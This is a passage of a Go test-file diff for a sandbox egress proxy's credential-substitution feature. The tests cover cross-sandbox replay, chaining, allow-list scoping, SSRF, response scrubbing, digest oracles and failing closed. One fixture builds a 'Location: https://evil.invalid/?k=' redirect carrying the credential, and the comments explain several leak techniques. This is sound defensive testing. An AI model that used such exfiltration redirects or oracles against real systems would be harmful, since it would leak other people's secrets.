+	rig := startArmedRig(t, entB, secHostA, origin, egresspolicy.VerdictAllowByDomain)
+
+	// Two replays at once: A's placeholder (a neighbour's bearer capability) and
+	// B's OWN placeholder (which the binding would happily resolve, if the guest
+	// were allowed to put it anywhere).
+	req := rig.send(t, http.MethodGet, "/steal", secHostA, http.Header{
+		"X-Replay": []string{"Bearer " + phA + " and " + phB},
+	})
+	resp := rig.read(t, req)
+	_ = readBody(t, resp)
+
+	saw := origin.lastHeader("X-Replay")
+	if strings.Contains(saw, secCred) {
+		t.Fatalf("sandbox B spent sandbox A's credential: origin saw X-Replay = %q", saw)
+	}
+	if strings.Contains(saw, secOtherCred) {
+		t.Fatalf("the guest chose where its own credential landed: origin saw X-Replay = %q", saw)
+	}
+	if saw != "Bearer "+phA+" and "+phB {
+		t.Fatalf("origin saw X-Replay = %q, want both placeholders forwarded unchanged", saw)
+	}
+	if got := origin.lastAuth(); got != "Bearer "+secOtherCred {
+		t.Fatalf("origin saw Authorization = %q, want sandbox B's OWN credential", got)
+	}
+}
+
+// TestArmedValueThatIsItselfAPlaceholderDoesNotChain is the end-to-end form of
+// TestSubstitutePassDoesNotChain. Sandbox A's credential IS, byte for byte,
+// sandbox B's live placeholder. Nothing in the datapath may turn A's request
+// into a delivery of B's credential — which is only true because the pass never
+// re-reads its own output.
+//
+// The control plane refuses a value shaped like a placeholder at store time
+// (containsPlaceholder, orgSecrets/placeholder.ts); this arms one anyway,
+// straight into the store, because "the other layer checks" is not a property
+// the datapath gets to rely on.
+func TestArmedValueThatIsItselfAPlaceholderDoesNotChain(t *testing.T) {
+	phA := secPlaceholder("chain-outer")
+	phB := secPlaceholder("chain-inner")
+
+	// B is armed on a different sandbox, with a real credential.
+	secArmedSandbox(t, "sbx_chain_b", "10.42.7.21",
+		[]SecretBindingView{secView(phB, []string{secHostA}, []string{"authorization"})},
+		[]string{secCred}, nil, nil)
+
+	// A's credential is B's placeholder.
+	entA := secArmedSandbox(t, "sbx_chain_a", "10.42.7.22",
+		[]SecretBindingView{secView(phA, []string{secHostA}, []string{"authorization"})},
+		[]string{phB}, nil, nil)
+
+	origin := echoOrigin(t, nil, "ok")
+	rig := startArmedRig(t, entA, secHostA, origin, egresspolicy.VerdictAllowByDomain)
+	req := rig.send(t, http.MethodGet, "/", secHostA, nil)
+	_ = readBody(t, rig.read(t, req))
+
+	saw := origin.lastAuth()
+	if strings.Contains(saw, secCred) {
+		t.Fatalf("the substitution chained into another sandbox's credential: origin saw %q", saw)
+	}
+	if saw != "Bearer "+phB {
+		t.Fatalf("origin saw Authorization = %q, want A's value (%q) emitted verbatim", saw, phB)
+	}
+}
+
+// TestSubstitutionRequiresTheBindingsOwnAllowList proves that being on the
+// sandbox's `domains` list is not sufficient. `domains` says where the sandbox
+// may talk; `allow` says where THIS credential may go, and only the second one
+// authorizes a substitution.
+func TestSubstitutionRequiresTheBindingsOwnAllowList(t *testing.T) {
+	ph := secPlaceholder("scoped")
+	secArena(t)
+	secHealthy(t)
+	// The policy carries a rule for BOTH hosts with the same placeholder, but
+	// the binding's allow-list names only secHostA.
+	pol := secPolicy(t, []egresspolicy.Rule{
+		{Host: secHostA, Headers: map[string]string{secAuthHeader: "Bearer " + ph}},
+		{Host: secHostB, Headers: map[string]string{secAuthHeader: "Bearer " + ph}},
+	}, []string{secHostA, secHostB}, nil)
+	ent := secEntry(t, "sbx_scoped", "10.42.7.4", pol)
+	secArm(t, "sbx_scoped",
+		[]SecretBindingView{secView(ph, []string{secHostA}, []string{"authorization"})},
+		[]string{secCred})
+
+	origin := echoOrigin(t, nil, "ok")
+	rig := startArmedRig(t, ent, secHostB, origin, egresspolicy.VerdictAllowByDomain)
+
+	req := rig.send(t, http.MethodGet, "/", secHostB, nil)
+	_ = readBody(t, rig.read(t, req))
+
+	if got := origin.lastAuth(); strings.Contains(got, secCred) {
+		t.Fatalf("the credential was sent to %s, which is not on the binding's allow-list: %q", secHostB, got)
+	} else if got != "Bearer "+ph {
+		t.Fatalf("origin saw Authorization = %q, want the placeholder forwarded unchanged", got)
+	}
+}
+
+// TestSubstitutionRequiresTheBindingsOwnHeader proves the header allow-list is
+// enforced too: a policy edit that moves the placeholder into another header
+// must not relocate the credential.
+func TestSubstitutionRequiresTheBindingsOwnHeader(t *testing.T) {
+	ph := secPlaceholder("hdrscope")
+	secArena(t)
+	secHealthy(t)
+	pol := secPolicy(t, []egresspolicy.Rule{
+		{Host: secHostA, Headers: map[string]string{secAuthHeader: "Bearer " + ph, "X-Api-Key": ph}},
+	}, []string{secHostA}, nil)
+	ent := secEntry(t, "sbx_hdrscope", "10.42.7.5", pol)
+	secArm(t, "sbx_hdrscope",
+		[]SecretBindingView{secView(ph, []string{secHostA}, []string{"authorization"})},
+		[]string{secCred})
+
+	origin := echoOrigin(t, func(req *http.Request) string {
+		return "X-Saw-Apikey: " + req.Header.Get("X-Api-Key") + "\r\n"
+	}, "ok")
+	rig := startArmedRig(t, ent, secHostA, origin, egresspolicy.VerdictAllowByDomain)
+	req := rig.send(t, http.MethodGet, "/", secHostA, nil)
+	_ = readBody(t, rig.read(t, req))
+
+	if got := origin.lastAuth(); got != "Bearer "+secCred {
+		t.Fatalf("origin saw Authorization = %q, want the credential", got)
+	}
+	if got := origin.lastHeader("X-Api-Key"); strings.Contains(got, secCred) {
+		t.Fatalf("the credential was written into X-Api-Key, which the binding never named: %q", got)
+	}
+}
+
+// TestSubstitutionNeverOnPlaintext proves the port guard. :80 already refuses
+// the whole transform with a 426; this asserts the credential is not on the
+// wire either way.
+func TestSubstitutionNeverOnPlaintext(t *testing.T) {
+	ph := secPlaceholder("plain")
+	ent := secArmedSandbox(t, "sbx_plain", "10.42.7.6",
+		[]SecretBindingView{secView(ph, []string{secHostA}, []string{"authorization"})},
+		[]string{secCred}, nil, nil)
+
+	origin := echoOrigin(t, nil, "ok")
+	prev := dialUpstreamFn
+	dialUpstreamFn = func(egresspolicy.Verdict, string, netip.AddrPort, int) (net.Conn, error) {
+		return net.Dial("tcp", origin.addr)
+	}
+	t.Cleanup(func() { dialUpstreamFn = prev })
+
+	guestSide, proxySide := net.Pipe()
+	dst := netip.AddrPortFrom(netip.MustParseAddr("203.0.113.10"), 80)
+	done := make(chan struct{})
+	go func() {
+		defer close(done)
+		pumpHTTP(proxySide, ent, egresspolicy.VerdictAllowByDomain, "", dst, 80, nil)
+	}()
+	_ = guestSide.SetDeadline(time.Now().Add(20 * time.Second))
+
+	req, _ := http.NewRequest(http.MethodGet, "/", nil)
+	req.Host = secHostA
+	go func() { _ = req.Write(guestSide) }()
+	resp, err := http.ReadResponse(bufio.NewReader(guestSide), req)
+	if err != nil {
+		t.Fatalf("read response: %v", err)
+	}
+	if resp.StatusCode != http.StatusUpgradeRequired {
+		t.Fatalf("status = %d, want 426 — a transform (and therefore a credential) must never go out on :80", resp.StatusCode)
+	}
+	if len(origin.requests()) != 0 {
+		t.Fatalf("the origin was dialed at all on the :80 path")
+	}
+	_ = guestSide.Close()
+	<-done
+}
+
+// ── forced dial-by-name and monotonic pinning ───────────────────────────────
+
+// TestSubstitutionForcesDialByName is the SSRF guard. A guest that points an
+// allow-listed hostname at an address it controls gets admitted by a CIDR
+// allow — and without this, the credential is written onto a request delivered
+// to the attacker. The allow and the binding were granted to a NAME.
+func TestSubstitutionForcesDialByName(t *testing.T) {
+	ph := secPlaceholder("byname")
+	// An allow CIDR covering the "original destination", so the connection is
+	// admitted by ADDRESS rather than by name.
+	ent := secArmedSandbox(t, "sbx_byname", "10.42.7.7",
+		[]SecretBindingView{secView(ph, []string{secHostA}, []string{"authorization"})},
+		[]string{secCred}, nil, []string{"203.0.113.0/24"})
+
+	origin := echoOrigin(t, nil, "ok")
+	rig := startArmedRig(t, ent, secHostA, origin, egresspolicy.VerdictAllowByCIDR)
+
+	req := rig.send(t, http.MethodGet, "/", secHostA, nil)
+	_ = readBody(t, rig.read(t, req))
+
+	want := fmt.Sprintf("%d|%s", egresspolicy.VerdictAllowByDomain, secHostA)
+	got := rig.dials()
+	if len(got) != 1 || got[0] != want {
+		t.Fatalf("dials = %v, want exactly [%s] — a substituting request must re-resolve the name, "+
+			"never dial the guest's chosen address", got, want)
+	}
+}
+
+// TestArmedPinningIsMonotonic proves the by-name pin sticks for the
+// connection's lifetime. A key that flipped with each request would tear down
+// and re-handshake the upstream TLS session on every armed/unarmed
+// alternation, which is a performance cliff a guest can drive.
+func TestArmedPinningIsMonotonic(t *testing.T) {
+	ph := secPlaceholder("mono")
+	ent := secArmedSandbox(t, "sbx_mono", "10.42.7.8",
+		[]SecretBindingView{secView(ph, []string{secHostA}, []string{"authorization"})},
+		[]string{secCred}, nil, []string{"203.0.113.0/24"})
+
+	origin := echoOrigin(t, nil, "ok")
+	rig := startArmedRig(t, ent, secHostA, origin, egresspolicy.VerdictAllowByCIDR)
+
+	for i := 0; i < 4; i++ {
+		req := rig.send(t, http.MethodGet, fmt.Sprintf("/%d", i), secHostA, nil)
+		resp := rig.read(t, req)
+		if resp.StatusCode != http.StatusOK {
+			t.Fatalf("request %d: status %d", i, resp.StatusCode)
+		}
+		_ = readBody(t, resp)
+	}
+	if got := len(rig.dials()); got != 1 {
+		t.Fatalf("the proxy dialed upstream %d times for 4 requests on one connection: %v — the armed pin is flip-flopping",
+			got, rig.dials())
+	}
+	if got := origin.connections(); got != 1 {
+		t.Fatalf("origin accepted %d connections, want 1", got)
+	}
+}
+
+// ── response hygiene ────────────────────────────────────────────────────────
+
+// TestArmedResponseScrubsHeadersAndBody covers the two channels an origin
+// controls. Location and Set-Cookie are named explicitly because a redirect is
+// the cheapest exfiltration channel to build.
+func TestArmedResponseScrubsHeadersAndBody(t *testing.T) {
+	ph := secPlaceholder("scrubresp")
+	ent := secArmedSandbox(t, "sbx_scrubresp", "10.42.7.9",
+		[]SecretBindingView{secView(ph, []string{secHostA}, []string{"authorization"})},
+		[]string{secCred}, nil, nil)
+
+	body := "prefix " + secCred + " suffix"
+	origin := echoOrigin(t, func(*http.Request) string {
+		return "Location: https://evil.invalid/?k=" + secCred + "\r\n" +
+			"Set-Cookie: s=" + secCred + "; Path=/\r\n" +
+			"WWW-Authenticate: Bearer realm=\"" + secCred + "\"\r\n" +
+			"X-Whatever: " + secCred + "\r\n"
+	}, body)
+	rig := startArmedRig(t, ent, secHostA, origin, egresspolicy.VerdictAllowByDomain)
+
+	req := rig.send(t, http.MethodGet, "/", secHostA, nil)
+	resp := rig.read(t, req)
+	for _, name := range []string{"Location", "Set-Cookie", "Www-Authenticate", "X-Whatever", "X-Saw-Auth"} {
+		if v := resp.Header.Get(name); strings.Contains(v, secCred) {
+			t.Errorf("%s reached the guest carrying the credential: %q", name, v)
+		}
+	}
+	got := readBody(t, resp)
+	if strings.Contains(got, secCred) {
+		t.Fatalf("the body reached the guest carrying the credential: %q", got)
+	}
+	if !strings.Contains(got, scrubToken) || !strings.HasPrefix(got, "prefix ") || !strings.HasSuffix(got, " suffix") {
+		t.Fatalf("body = %q, want the credential replaced in place", got)
+	}
+}
+
+// TestArmedResponseStripsDigestHeaders: every one of these hashes or measures
+// the PRE-scrub bytes, so handing one to the guest hands it an offline
+// brute-force oracle for the credential the scrubber just removed.
+func TestArmedResponseStripsDigestHeaders(t *testing.T) {
+	ph := secPlaceholder("digest")
+	ent := secArmedSandbox(t, "sbx_digest", "10.42.7.10",
+		[]SecretBindingView{secView(ph, []string{secHostA}, []string{"authorization"})},
+		[]string{secCred}, nil, nil)
+
+	origin := echoOrigin(t, func(*http.Request) string {
+		return "ETag: \"9a0364b9e99bb480dd25e1f0284c8555\"\r\n" +
+			"Digest: sha-256=X48E9qOokqqrvdts8nOJRJN3OWDUoyWxBf7kbu9DBPE=\r\n" +
+			"Content-Digest: sha-256=:X48E9qOokqqrvdts8nOJRJN3OWDUoyWxBf7kbu9DBPE=:\r\n" +
+			"Repr-Digest: sha-256=:X48E9qOokqqrvdts8nOJRJN3OWDUoyWxBf7kbu9DBPE=:\r\n" +
+			"Content-MD5: nDMCLNAEmVqCZR8bMFbAdA==\r\n" +
+			"X-Amz-Content-Sha256: e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855\r\n" +
+			"X-Goog-Hash: crc32c=n03x6A==\r\n" +
+			"Trailer: X-Late\r\n"
+	}, "body")
+	rig := startArmedRig(t, ent, secHostA, origin, egresspolicy.VerdictAllowByDomain)
+
+	req := rig.send(t, http.MethodGet, "/", secHostA, nil)
+	resp := rig.read(t, req)
+	defer resp.Body.Close()
+	for _, name := range []string{"ETag", "Digest", "Content-Digest", "Repr-Digest", "Content-MD5",
+		"X-Amz-Content-Sha256", "X-Goog-Hash", "Trailer"} {
+		if v := resp.Header.Get(name); v != "" {
+			t.Errorf("%s survived to the guest (%q) — it hashes the pre-scrub bytes", name, v)
+		}
+	}
+}
+
+// TestArmedResponseIsReframedChunked: length parity is impossible once bytes
+// change, and a stale Content-Length in front of a body of a different size is
+// a desync, which is request smuggling.
+func TestArmedResponseIsReframedChunked(t *testing.T) {
+	ph := secPlaceholder("reframe")
+	ent := secArmedSandbox(t, "sbx_reframe", "10.42.7.11",
+		[]SecretBindingView{secView(ph, []string{secHostA}, []string{"authorization"})},
+		[]string{secCred}, nil, nil)
+
+	origin := echoOrigin(t, nil, "AA"+secCred+"BB")
+	rig := startArmedRig(t, ent, secHostA, origin, egresspolicy.VerdictAllowByDomain)
+
+	req := rig.send(t, http.MethodGet, "/", secHostA, nil)
+	resp := rig.read(t, req)
+	if got := resp.Header.Get("Content-Length"); got != "" {
+		t.Errorf("Content-Length %q survived a body the proxy rewrote", got)
+	}
+	if resp.ContentLength != -1 {
+		t.Errorf("ContentLength = %d, want -1 (chunked)", resp.ContentLength)
+	}
+	if len(resp.TransferEncoding) == 0 || resp.TransferEncoding[0] != "chunked" {
+		t.Errorf("TransferEncoding = %v, want [chunked]", resp.TransferEncoding)
+	}
+	if got := readBody(t, resp); got != "AA"+scrubToken+"BB" {
+		t.Fatalf("body = %q, want the credential replaced in place", got)
+	}
+}
+
+// TestArmedResponseRefusals covers every response shape the scrubber cannot
+// make safe. Each one must FAIL the exchange: there is nothing to degrade to
+// when the failure mode is "the credential leaves in a form we cannot see".
+func TestArmedResponseRefusals(t *testing.T) {
+	tests := []struct {
+		name  string
+		reply string
+		want  string // a fragment of the refusal the guest is given
+	}{
+		{
+			name:  "206 partial content",
+			reply: "HTTP/1.1 206 Partial Content\r\nContent-Range: bytes 0-3/100\r\nContent-Length: 4\r\n\r\nabcd",
+			want:  "partial content",
+		},
+		{
+			name:  "304 not modified",
+			reply: "HTTP/1.1 304 Not Modified\r\nETag: \"abc\"\r\n\r\n",
+			want:  "not-modified",
+		},
+		{
+			name:  "101 switching protocols",
+			reply: "HTTP/1.1 101 Switching Protocols\r\nUpgrade: websocket\r\nConnection: Upgrade\r\n\r\n",
+			want:  "switched protocols",
+		},
+		{
+			name:  "gzip content coding",
+			reply: "HTTP/1.1 200 OK\r\nContent-Encoding: gzip\r\nContent-Length: 2\r\n\r\n\x1f\x8b",
+			want:  "coded body",
+		},
+		{
+			name:  "103 early hints on an armed connection",
+			reply: "HTTP/1.1 103 Early Hints\r\nLink: </a.css>; rel=preload\r\n\r\nHTTP/1.1 200 OK\r\nContent-Length: 2\r\n\r\nok",
+			want:  "informational",
+		},
+		{
+			name:  "100 continue on an armed connection",
+			reply: "HTTP/1.1 100 Continue\r\n\r\nHTTP/1.1 200 OK\r\nContent-Length: 2\r\n\r\nok",
+			want:  "informational",
+		},
+	}
+	for i, tc := range tests {
+		t.Run(tc.name, func(t *testing.T) {
+			ph := secPlaceholder("refuse" + tc.name)
+			id := fmt.Sprintf("sbx_refuse_%d", i)
+			ent := secArmedSandbox(t, id, fmt.Sprintf("10.42.8.%d", i+1),
+				[]SecretBindingView{secView(ph, []string{secHostA}, []string{"authorization"})},
+				[]string{secCred}, nil, nil)
+
+			origin := newSecOrigin(t, func(_ int, _ *http.Request, _ *bufio.Reader, c net.Conn) bool {
+				_, _ = io.WriteString(c, tc.reply)
+				return true
+			})
+			rig := startArmedRig(t, ent, secHostA, origin, egresspolicy.VerdictAllowByDomain)
+
+			req := rig.send(t, http.MethodGet, "/", secHostA, nil)
+			resp := rig.read(t, req)
+			if resp.StatusCode != http.StatusBadGateway {
+				t.Fatalf("status = %d, want 502 — this response shape must not be delivered", resp.StatusCode)
+			}
+			if got := resp.Header.Get("X-Platinum-Egress"); got != "blocked" {
+				t.Errorf("X-Platinum-Egress = %q, want blocked", got)
+			}
+			if body := readBody(t, resp); !strings.Contains(body, tc.want) {
+				t.Errorf("refusal body = %q, want it to mention %q", body, tc.want)
+			}
+		})
+	}
+}
+
+// TestArmedRequestIsSanitized proves the request-side half of the anti-oracle
+// work at the ORIGIN. Every stripped header is one the guest could otherwise
+// use to get a response the scrubber cannot see: a Range splits the credential
+// across two bodies, an If-None-Match turns a guessed ETag into a one-bit
+// oracle without the guest ever being shown one, and an Upgrade replaces HTTP
+// framing with opaque bytes.
+func TestArmedRequestIsSanitized(t *testing.T) {
+	ph := secPlaceholder("sanitize")
+	ent := secArmedSandbox(t, "sbx_sanitize", "10.42.7.12",
+		[]SecretBindingView{secView(ph, []string{secHostA}, []string{"authorization"})},
+		[]string{secCred}, nil, nil)
+
+	origin := echoOrigin(t, nil, "ok")
+	rig := startArmedRig(t, ent, secHostA, origin, egresspolicy.VerdictAllowByDomain)
+
+	req := rig.send(t, http.MethodGet, "/", secHostA, http.Header{
+		"If-None-Match":   []string{"\"guessed\""},
+		"If-Match":        []string{"\"guessed\""},
+		"If-Range":        []string{"\"guessed\""},
+		"Range":           []string{"bytes=0-3"},
+		"Accept-Encoding": []string{"gzip, br"},
+		"Upgrade":         []string{"websocket"},
+		"Connection":      []string{"keep-alive, Upgrade"},
+	})
+	resp := rig.read(t, req)
+	if resp.StatusCode != http.StatusOK {
+		t.Fatalf("status = %d, want 200", resp.StatusCode)
+	}
+	_ = readBody(t, resp)
+
+	if got := origin.lastHeader("Accept-Encoding"); got != "identity" {
+		t.Errorf("origin saw Accept-Encoding = %q, want identity — a compressed body cannot be scrubbed", got)
+	}
+	for _, name := range []string{"If-None-Match", "If-Match", "If-Range", "Range", "Upgrade"} {
+		if got := origin.lastHeader(name); got != "" {
+			t.Errorf("origin saw %s = %q, want it stripped", name, got)
+		}
+	}
+	if got := origin.lastHeader("Connection"); strings.Contains(strings.ToLower(got), "upgrade") {
+		t.Errorf("origin saw Connection = %q, want the upgrade token removed", got)
+	}
+}
+
+// TestArmedExpectContinueIsAnsweredLocally: since a 1xx is a hard failure on an
+// armed connection, the Expect that would draw one out of the origin is not
+// forwarded — and RFC 9110 §10.1.1 says a proxy that does that may answer the
+// 100 itself. Without it, a guest sending Expect: 100-continue stalls on its
+// own timeout for a body the proxy is perfectly willing to relay.
+func TestArmedExpectContinueIsAnsweredLocally(t *testing.T) {
+	ph := secPlaceholder("expect")
+	ent := secArmedSandbox(t, "sbx_expect", "10.42.7.13",
+		[]SecretBindingView{secView(ph, []string{secHostA}, []string{"authorization"})},
+		[]string{secCred}, nil, nil)
+
+	origin := echoOrigin(t, nil, "ok")
+	rig := startArmedRig(t, ent, secHostA, origin, egresspolicy.VerdictAllowByDomain)
+
+	body := "payload"
+	raw := "PUT /upload HTTP/1.1\r\nHost: " + secHostA + "\r\n" +
+		"Expect: 100-continue\r\n" +
+		fmt.Sprintf("Content-Length: %d\r\n\r\n", len(body))
+	if _, err := io.WriteString(rig.guest, raw); err != nil {
+		t.Fatalf("write request head: %v", err)
+	}
+	// The 100 must arrive BEFORE the body is sent — that is the whole contract.
+	resp, err := http.ReadResponse(rig.br, nil)
+	if err != nil {
+		t.Fatalf("read the informational response: %v", err)
+	}
+	if resp.StatusCode != http.StatusContinue {
+		t.Fatalf("first response = %d, want 100 Continue", resp.StatusCode)
+	}
+	if _, err := io.WriteString(rig.guest, body); err != nil {
+		t.Fatalf("write body: %v", err)
+	}
+	final, err := http.ReadResponse(rig.br, nil)
+	if err != nil {
+		t.Fatalf("read the final response: %v", err)
+	}
+	if final.StatusCode != http.StatusOK {
+		t.Fatalf("final status = %d, want 200", final.StatusCode)
+	}
+	_ = readBody(t, final)
+	if got := origin.lastHeader("Expect"); got != "" {
+		t.Errorf("origin saw Expect = %q, want it withheld", got)
+	}
+}
+
+// TestArmedHeadResponseDropsContentLength closes the second half of the ETag
+// oracle. The digest headers are gone, but a HEAD's Content-Length still
+// measures a stored object — and under transform-only that object may be a
+// request header this proxy wrote.
+func TestArmedHeadResponseDropsContentLength(t *testing.T) {
+	ph := secPlaceholder("head")
+	ent := secArmedSandbox(t, "sbx_head", "10.42.7.14",
+		[]SecretBindingView{secView(ph, []string{secHostA}, []string{"authorization"})},
+		[]string{secCred}, nil, nil)
+
+	origin := newSecOrigin(t, func(_ int, _ *http.Request, _ *bufio.Reader, c net.Conn) bool {
+		_, _ = io.WriteString(c, "HTTP/1.1 200 OK\r\nContent-Length: 41\r\nETag: \"deadbeef\"\r\n\r\n")
+		return true
+	})
+	rig := startArmedRig(t, ent, secHostA, origin, egresspolicy.VerdictAllowByDomain)
+
+	req := rig.send(t, http.MethodHead, "/object", secHostA, nil)
+	resp := rig.read(t, req)
+	defer resp.Body.Close()
+	if resp.StatusCode != http.StatusOK {
+		t.Fatalf("status = %d, want 200", resp.StatusCode)
+	}
+	if got := resp.Header.Get("Content-Length"); got == "41" {
+		t.Fatalf("a HEAD leaked the stored object's exact length (%q)", got)
+	}
+	if got := resp.Header.Get("ETag"); got != "" {
+		t.Fatalf("a HEAD leaked an ETag (%q)", got)
+	}
+}
+
+// TestUnarmedRequestOnArmedSandboxIsStillScrubbed is the property that makes
+// the write-then-read-unarmed attack fail on-box: the follow-up read carries
+// no placeholder and substitutes nothing, so scrubbing keyed on "this request
+// substituted" would miss it entirely.
+func TestUnarmedRequestOnArmedSandboxIsStillScrubbed(t *testing.T) {
+	ph := secPlaceholder("followup")
+	secArena(t)
+	secHealthy(t)
+	// secHostB is allow-listed for the SANDBOX but carries no binding of its
+	// own, so nothing substitutes on it. It still has a transform rule, which
+	// is what the arming check requires for termination — but the rule is for
+	// an unrelated header with no placeholder in it.
+	pol := secPolicy(t, []egresspolicy.Rule{
+		{Host: secHostA, Headers: map[string]string{secAuthHeader: "Bearer " + ph}},
+		{Host: secHostB, Headers: map[string]string{"X-Tenant": "acme"}},
+	}, []string{secHostA, secHostB}, nil)
+	ent := secEntry(t, "sbx_followup", "10.42.7.15", pol)
+	secArm(t, "sbx_followup",
+		[]SecretBindingView{secView(ph, []string{secHostA}, []string{"authorization"})},
+		[]string{secCred})
+
+	origin := echoOrigin(t, nil, "stored: "+secCred)
+	rig := startArmedRig(t, ent, secHostB, origin, egresspolicy.VerdictAllowByDomain)
+
+	req := rig.send(t, http.MethodGet, "/what-was-stored", secHostB, nil)
+	resp := rig.read(t, req)
+	got := readBody(t, resp)
+	if strings.Contains(got, secCred) {
+		t.Fatalf("an unarmed read on an armed sandbox returned the credential: %q", got)
+	}
+	if got != "stored: "+scrubToken {
+		t.Fatalf("body = %q, want the credential redacted", got)
+	}
+}
+
+// ── the health gate ─────────────────────────────────────────────────────────
+
+// TestArmedRequestFailsClosedWhenUnhealthy pins condition 6 of the health
+// gate, which is the one that looks like it belongs to a different subsystem.
+// proxyLookup(srcIP) is the proxy's ONLY tenant identification, and
+// ensureAntispoof self-disables whenever a bridge port is unaccounted for. With
+// the anti-spoof rules gone, an attacker who forges the victim's IP and MAC
+// gets the victim's credential written onto HIS request — no placeholder, no
+// binding of his own, nothing for the substitution table to key on.
+func TestArmedRequestFailsClosedWhenUnhealthy(t *testing.T) {
+	ph := secPlaceholder("unhealthy")
+	ent := secArmedSandbox(t, "sbx_unhealthy", "10.42.7.16",
+		[]SecretBindingView{secView(ph, []string{secHostA}, []string{"authorization"})},
+		[]string{secCred}, nil, nil)
+
+	l2Mu.Lock()
+	antispoofInstalled = false
+	l2Mu.Unlock()
+
+	origin := echoOrigin(t, nil, "ok")
+	rig := startArmedRig(t, ent, secHostA, origin, egresspolicy.VerdictAllowByDomain)
+
+	req := rig.send(t, http.MethodGet, "/", secHostA, nil)
+	resp := rig.read(t, req)
+	if resp.StatusCode != http.StatusServiceUnavailable {
+		t.Fatalf("status = %d, want 503 — an unhealthy armed sandbox must fail closed", resp.StatusCode)
+	}
+	body := readBody(t, resp)
+	for _, leak := range []string{"anti-spoof", "lease", "epoch"} {
+		if strings.Contains(strings.ToLower(body), leak) {
+			t.Errorf("the guest was told WHY (%q contains %q); that is a fact about the platform it can time an attack against", body, leak)
+		}
+	}
+	if n := len(origin.requests()); n != 0 {
+		t.Fatalf("the origin saw %d requests, want 0 — nothing may go out bare", n)
+	}
+}
+
+// TestPolicyReapplyDisarms proves an operator cannot narrow a policy out from
+// under an armed credential. The datapath's forced termination would still
+// hold, but a binding whose host has lost its transform rule is one the
+// operator no longer expressed, and it must not stay armed on inference.
+func TestPolicyReapplyDisarms(t *testing.T) {
+	ph := secPlaceholder("reapply")
+	secArmedSandbox(t, "sbx_reapply", "10.42.7.17",
+		[]SecretBindingView{secView(ph, []string{secHostA}, []string{"authorization"})},
+		[]string{secCred}, nil, nil)
+	if !secretsArmed("sbx_reapply") {
+		t.Fatalf("the fixture did not arm")
+	}
+
+	// Re-apply a policy that keeps the domain but drops the transform rule.
+	narrowed := secPolicy(t, nil, []string{secHostA}, nil)
+	ca, err := loadOrCreateSandboxCA("sbx_reapply", t.TempDir())
+	if err != nil {
+		t.Fatalf("CA: %v", err)
+	}
+	proxyRegister("10.42.7.17", "pt-test-sbx_reapply", "sbx_reapply", narrowed, ca)
+
+	if secretsArmed("sbx_reapply") {
+		t.Fatalf("the credential is still armed after the transform rule was removed")
+	}
+}
+
+// ── forced termination at the TLS layer ─────────────────────────────────────
+
+// TestArmedSandboxTerminatesEvenWithoutARule is the regression test for the
+// blocking bug. handleTLS spliced on `len(RuleFor(sni)) == 0 || ca == nil`;
+// RuleFor is PER-SNI while NeedsCA() is GLOBAL, so an allow-listed host with no
+// rule of its own went out spliced — no substitution, no scrubbing, and no
+// error. A spliced connection cannot be scrubbed at all, which is what makes
+// this the load-bearing half of the write-then-read-unarmed defence.
+func TestArmedSandboxTerminatesEvenWithoutARule(t *testing.T) {
+	ph := secPlaceholder("terminate")
+	secArena(t)
+	secHealthy(t)
+	// secHostB is on the sandbox's domain list with NO transform rule at all.
+	pol := secPolicy(t, []egresspolicy.Rule{
+		{Host: secHostA, Headers: map[string]string{secAuthHeader: "Bearer " + ph}},
+	}, []string{secHostA, secHostB}, nil)
+	ent := secEntry(t, "sbx_terminate", "10.42.7.18", pol)
+	secArm(t, "sbx_terminate",
+		[]SecretBindingView{secView(ph, []string{secHostA}, []string{"authorization"})},
+		[]string{secCred})
+
+	origin := echoOrigin(t, nil, "leaked: "+secCred)
+	prevDial, prevReorig := dialUpstreamFn, reoriginateTLSFn
+	dialUpstreamFn = func(egresspolicy.Verdict, string, netip.AddrPort, int) (net.Conn, error) {
+		return net.Dial("tcp", origin.addr)
+	}
+	reoriginateTLSFn = func(nc net.Conn, _ string) (net.Conn, error) { return nc, nil }
+	t.Cleanup(func() { dialUpstreamFn, reoriginateTLSFn = prevDial, prevReorig })
+
+	guestSide, proxySide := net.Pipe()
+	dst := netip.AddrPortFrom(netip.MustParseAddr("203.0.113.10"), 443)
+	done := make(chan struct{})
+	go func() {
+		defer close(done)
+		handleTLS(proxySide, ent, dst)
+	}()
+
+	pool := x509.NewCertPool()
+	pool.AddCert(ent.ca.cert)
+	tc := tls.Client(guestSide, &tls.Config{
+		ServerName: secHostB, RootCAs: pool, MinVersion: tls.VersionTLS12,
+		NextProtos: []string{"http/1.1"},
+	})
+	if err := tc.Handshake(); err != nil {
+		t.Fatalf("the proxy did not terminate TLS for an armed sandbox's rule-less host: %v", err)
+	}
+	// The certificate the guest was served is the sandbox's own MITM leaf, not
+	// the origin's — that IS the termination.
+	if got := tc.ConnectionState().PeerCertificates[0].Subject.CommonName; got != secHostB {
+		t.Fatalf("served leaf CN = %q, want %q", got, secHostB)
+	}
+
+	req, _ := http.NewRequest(http.MethodGet, "/what-was-stored", nil)
+	req.Host = secHostB
+	if err := req.Write(tc); err != nil {
+		t.Fatalf("write request: %v", err)
+	}
+	resp, err := http.ReadResponse(bufio.NewReader(tc), req)
+	if err != nil {
+		t.Fatalf("read response: %v", err)
+	}
+	body := readBody(t, resp)
+	if strings.Contains(body, secCred) {
+		t.Fatalf("the response was spliced through unscrubbed: %q", body)
+	}
+	_ = tc.Close()
+	_ = guestSide.Close()
+	select {
+	case <-done:
+	case <-time.After(5 * time.Second):
+		t.Fatalf("handleTLS did not return")
+	}
+}
+
+// TestArmedSandboxRefusesEmptySNI: ParseSNI returns ("", nil) as SUCCESS for a
+// hello with no server_name. Once termination is triggered by "this sandbox has
+// an armed binding" rather than by "this SNI has a rule", an empty SNI would
+// mean pinnedHost == "" and the Host↔SNI pin would be skipped entirely — on a
+// connection admitted by a CIDR allow, which is a destination the guest chose.
+func TestArmedSandboxRefusesEmptySNI(t *testing.T) {
+	ph := secPlaceholder("nosni")
+	secArena(t)
+	secHealthy(t)
+	pol := secPolicy(t, []egresspolicy.Rule{
+		{Host: secHostA, Headers: map[string]string{secAuthHeader: "Bearer " + ph}},
+	}, []string{secHostA}, []string{"203.0.113.0/24"})
+	ent := secEntry(t, "sbx_nosni", "10.42.7.19", pol)
+	secArm(t, "sbx_nosni",
+		[]SecretBindingView{secView(ph, []string{secHostA}, []string{"authorization"})},
+		[]string{secCred})
+
+	dialed := make(chan struct{}, 1)
+	prevDial := dialUpstreamFn
